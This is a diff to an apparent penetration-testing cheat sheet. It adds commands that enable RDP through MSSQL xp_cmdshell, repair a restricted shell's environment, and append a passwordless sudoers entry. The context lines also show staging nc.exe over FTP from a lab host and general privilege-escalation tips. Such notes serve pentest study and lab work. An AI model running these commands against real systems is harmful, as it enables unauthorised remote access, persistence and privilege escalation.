@@ -261,6 +261,9 @@ if you see a list of databases, you are system administrator!
 `xp_cmdshell 'dir C:\'`    
 `go`    
 
+**Enable RDP**     
+`xp_cmdshell 'reg add "HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Control\Terminal Server" /v fDenyTSConnections /t REG_DWORD /d 0 /f'`    
+
 **Uploading nc.exe to windows environment in mssql shell**    
 
 `xp_cmdshell echo open 10.11.0.169 > ftp.txt`    
@@ -284,6 +287,11 @@ if you see a list of databases, you are system administrator!
 `/bin/bash`    
 `export PATH=$PATH:/bin/`    
 `export PATH=$PATH:/usr/bin`    
+
+### * SHELL, PATH IS MISSING    
+`export PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin`    
+`export TERM=xterm`     
+`export SHELL=bash`    
 
 ## Privilege Escalation
 ***
@@ -326,6 +334,7 @@ if user can write into these files , just add root user and password by:
 
 if user can write into this file, just add user to sudoer list    
 `username ALL=(ALL) ALL`    
+`echo "currentusername ALL=NOPASSWD:ALL" >> /etc/sudoers`    
 
 **Home Directory**
 Go to users home directory and read in their Desktop/Documents if theres any interesting files    
